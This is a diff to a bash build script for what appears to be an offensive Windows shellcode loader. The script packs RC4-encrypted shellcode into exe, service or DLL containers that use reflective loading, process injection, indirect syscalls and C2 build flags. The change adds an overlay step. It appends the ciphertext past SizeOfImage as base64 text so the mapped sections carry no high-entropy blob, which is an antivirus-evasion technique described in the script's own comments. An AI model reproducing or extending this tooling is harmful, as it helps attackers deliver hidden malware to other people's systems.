@@ -18,6 +18,13 @@
 #   exe      plain console executable (no service code)
 #   dll      DLL exporting Run() for in-memory or normal loading
 #
+# In every on-disk container the RC4-encrypted shellcode is appended past
+# SizeOfImage as wrapped base64 with an OVL1 trailer (see overlay.c), so the
+# mapped section table carries no high-entropy payload blob; the container
+# reads its own file at run time (overlay_read.c). A DLL that may be mapped
+# from memory cannot read its own file, so --format dll keeps the ciphertext in
+# a data section instead.
+#
 # The packed artifacts are embedded with .incbin (stage_data.S), not RCDATA,
 # so the DLL form works when mapped in memory. Shared payload sources are
 # mirrored into the operator workspace next to this module: rc4 comes from
@@ -47,6 +54,20 @@ strip_image() {
 	local file="$1"
 	if [[ -n "${PACK_OUT:-}" && -x "./$PACK_OUT" ]]; then
 		"./$PACK_OUT" scrub "$file"
+	fi
+}
+
+# overlay_image appends the RC4 ciphertext to the final image as 76-column
+# base64 text plus a 20-byte OVL1 trailer, past SizeOfImage, and re-stamps the
+# PE checksum. The running container reads its own file and decodes it, so the
+# mapped section table carries no high-entropy payload blob. It runs after
+# scrub/identity; a container that may be mapped from memory keeps its payload
+# in a data section instead and skips this step.
+overlay_image() {
+	local file="$1"
+	shift
+	if [[ -n "${OVERLAY_OUT:-}" && -x "./$OVERLAY_OUT" && -f payload.bin ]]; then
+		"./$OVERLAY_OUT" "$file" "$@" payload.bin
 	fi
 }
 
@@ -294,6 +315,13 @@ fi
 SMW_FLAG=""
 [[ "$SMW" == on && "$ARCH_SMW_OK" == 1 ]] && SMW_FLAG="-DNTSYS_SMW"
 
+# A DLL may be mapped from memory instead of loaded from disk, so it cannot
+# read its own file and keeps the ciphertext in a data section. Every on-disk
+# container (exe, service) carries the payload in an appended overlay, outside
+# the mapped sections.
+EMBED_PAYLOAD=0
+[[ "$FORMAT" == dll ]] && EMBED_PAYLOAD=1
+
 HOSTCC=""
 for c in cc gcc clang; do
 	if command -v "$c" >/dev/null 2>&1; then
@@ -395,6 +423,11 @@ if [[ "$SELF_CONTAINER" == 1 ]]; then
 else
 	echo "    stage:     packed (RC4 stage DLL + shellcode blob)"
 fi
+if [[ "$EMBED_PAYLOAD" == 1 ]]; then
+	echo "    payload:   data section (a DLL may be mapped from memory)"
+else
+	echo "    payload:   overlay past SizeOfImage (not in the section table)"
+fi
 echo "    smw:       $SMW_DESC"
 echo "    verify:    ${VERIFY_MS} ms"
 echo "    output:    $OUTPUT_ABS"
@@ -409,7 +442,8 @@ cp "$SCRIPT_DIR"/loader.c "$SCRIPT_DIR"/selfload.c "$SCRIPT_DIR"/stager.c "$SCRI
 	"$SCRIPT_DIR"/bootstrap.c "$SCRIPT_DIR"/bootstrap.h \
 	"$SCRIPT_DIR"/reflect.c "$SCRIPT_DIR"/reflect.h \
 	"$SCRIPT_DIR"/stage_abi.h "$SCRIPT_DIR"/stage_data.h \
-	"$SCRIPT_DIR"/pack.c "$SCRIPT_DIR"/config.h \
+	"$SCRIPT_DIR"/pack.c "$SCRIPT_DIR"/overlay.c "$SCRIPT_DIR"/overlay_read.c \
+	"$SCRIPT_DIR"/overlay_read.h "$SCRIPT_DIR"/config.h \
 	"$SCRIPT_DIR"/winapi.c "$SCRIPT_DIR"/winapi.h \
 	"$SCRIPT_DIR"/winapi_types.h "$SCRIPT_DIR"/wl_hashes.h \
 	"$SCRIPT_DIR"/wide.h "$SCRIPT_DIR"/loader_compat.c \
@@ -512,6 +546,22 @@ else
 	./"$PACK_OUT" "$SHELLCODE_ABS" payload.bin key.bin
 fi
 
+# Host-native overlay packer. Every on-disk container appends its ciphertext
+# past SizeOfImage and reads it back at run time, so a build that cannot
+# produce the helper must fail instead of emitting an image without a payload.
+OVERLAY_OUT=""
+if [[ "$EMBED_PAYLOAD" == 0 ]]; then
+	"$HOSTCC" -O2 -Wall -o overlay overlay.c
+	if [[ -x "overlay" ]]; then
+		OVERLAY_OUT="overlay"
+	elif [[ -x "overlay.exe" ]]; then
+		OVERLAY_OUT="overlay.exe"
+	else
+		echo "[-] overlay helper failed to build" >&2
+		exit 1
+	fi
+fi
+
 # ---- in-process loader: one PE, one encrypted blob, no stage ----
 # Selected with --inject self --format exe (console main) or dll (exported
 # Run). It omits the stage DLL, reflective mapping, injection of another
@@ -528,17 +578,21 @@ if [[ "$SELF_CONTAINER" == 1 ]]; then
 #define SYM(x) x
 #endif
 .section .rdata,"dr"
-.global SYM(staged_loader_payload_start)
-SYM(staged_loader_payload_start):
-.incbin "payload.bin"
-.global SYM(staged_loader_payload_end)
-SYM(staged_loader_payload_end):
 .global SYM(staged_loader_key_start)
 SYM(staged_loader_key_start):
 .incbin "key.bin"
 .global SYM(staged_loader_key_end)
 SYM(staged_loader_key_end):
 EOF
+		if [[ "$EMBED_PAYLOAD" == 1 ]]; then
+			cat <<'EOF'
+.global SYM(staged_loader_payload_start)
+SYM(staged_loader_payload_start):
+.incbin "payload.bin"
+.global SYM(staged_loader_payload_end)
+SYM(staged_loader_payload_end):
+EOF
+		fi
 	} >stage_data.S
 
 	"${CC_CMD[@]}" -c stage_data.S -o stage_data.o
@@ -548,7 +602,7 @@ EOF
 	SELF_ENTRY=main
 	SELF_IS_DLL=0
 	if [[ "$FORMAT" == dll ]]; then
-		SELF_DLL_FLAG="-DSELF_DLL=1"
+		SELF_DLL_FLAG="-DSELF_DLL=1 -DSTAGED_PAYLOAD_EMBEDDED=1"
 		SELF_BUILT=loader_out.dll
 		SELF_SUBSYSTEM=WINDOWS
 		SELF_ENTRY=DllMainCRTStartup
@@ -558,7 +612,8 @@ EOF
 		-DWINVER=0x0601 -D_WIN32_WINNT=0x0601 $SELF_DLL_FLAG $SMW_FLAG \
 		-I. -c selfload.c -o selfload.o
 	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4.o
-	SELF_OBJS="selfload.o rc4.o stage_data.o"
+	"${CC_CMD[@]}" $RELEASE_CFLAGS $C2_CFLAGS -c overlay_read.c -o overlay_read.o
+	SELF_OBJS="selfload.o rc4.o stage_data.o overlay_read.o"
 	if [[ "$ARCH" == x64 || "$ARCH" == amd64 ]]; then
 		# The in-process container issues the same indirect syscalls as the
 		# injected one, so it carries the same ntsys layer and, when smw is
@@ -580,6 +635,9 @@ EOF
 		exit 1
 	fi
 	strip_image "$SELF_BUILT"
+	if [[ "$EMBED_PAYLOAD" == 0 ]]; then
+		overlay_image "$SELF_BUILT"
+	fi
 	magic="$(head -c 2 "$SELF_BUILT" | od -An -tx1 | tr -d ' \n')"
 	if [[ "$magic" != "4d5a" ]]; then
 		echo "[-] output is not a PE ($magic)" >&2
@@ -647,21 +705,33 @@ strip_image stage.dll
 #define SYM(x) x
 #endif
 .section .rdata,"dr"
+EOF
+	if [[ "$EMBED_PAYLOAD" == 1 ]]; then
+		cat <<'EOF'
 .global SYM(staged_loader_stage_start)
 SYM(staged_loader_stage_start):
 .incbin "stage.bin"
 .global SYM(staged_loader_stage_end)
 SYM(staged_loader_stage_end):
+EOF
+	fi
+	cat <<'EOF'
 .global SYM(staged_loader_stage_key_start)
 SYM(staged_loader_stage_key_start):
 .incbin "stage_key.bin"
 .global SYM(staged_loader_stage_key_end)
 SYM(staged_loader_stage_key_end):
+EOF
+	if [[ "$EMBED_PAYLOAD" == 1 ]]; then
+		cat <<'EOF'
 .global SYM(staged_loader_payload_start)
 SYM(staged_loader_payload_start):
 .incbin "payload.bin"
 .global SYM(staged_loader_payload_end)
 SYM(staged_loader_payload_end):
+EOF
+	fi
+	cat <<'EOF'
 .global SYM(staged_loader_key_start)
 SYM(staged_loader_key_start):
 .incbin "key.bin"
@@ -675,15 +745,18 @@ EOF
 "${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c bootstrap.c -o bootstrap.o
 "${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c reflect.c -o reflect.o
 "${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4_host.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS $C2_CFLAGS -c overlay_read.c -o overlay_read.o
 
-HOST_OBJS="bootstrap.o reflect.o rc4_host.o stage_data.o"
+EMBED_FLAG=""
+[[ "$EMBED_PAYLOAD" == 1 ]] && EMBED_FLAG="-DSTAGED_PAYLOAD_EMBEDDED=1"
+HOST_OBJS="bootstrap.o reflect.o rc4_host.o stage_data.o overlay_read.o"
 if [[ "$FORMAT" == dll ]]; then
-	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c dllhost.c -o host.o
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} $EMBED_FLAG -c dllhost.c -o host.o
 	# --dynamicbase lets the DLL relocate when mapped in memory.
 	link_pe loader_out.dll WINDOWS DllMainCRTStartup 1 host.o $HOST_OBJS
 	BUILT="loader_out.dll"
 else
-	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -DUNICODE -D_UNICODE \
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} $EMBED_FLAG -DUNICODE -D_UNICODE \
 		-DWINVER=0x0601 -D_WIN32_WINNT=0x0601 -c stager.c -o host.o
 	link_pe loader_out.exe CONSOLE main 0 host.o $HOST_OBJS
 	BUILT="loader_out.exe"
@@ -700,6 +773,9 @@ if [[ "$magic" != "4d5a" ]]; then
 	exit 1
 fi
 strip_image "$BUILT"
+if [[ "$EMBED_PAYLOAD" == 0 ]]; then
+	overlay_image "$BUILT" stage.bin
+fi
 
 cp "$BUILT" "$OUTPUT_ABS"
 SIZE="$(wc -c <"$OUTPUT_ABS" | tr -d '[:space:]')"
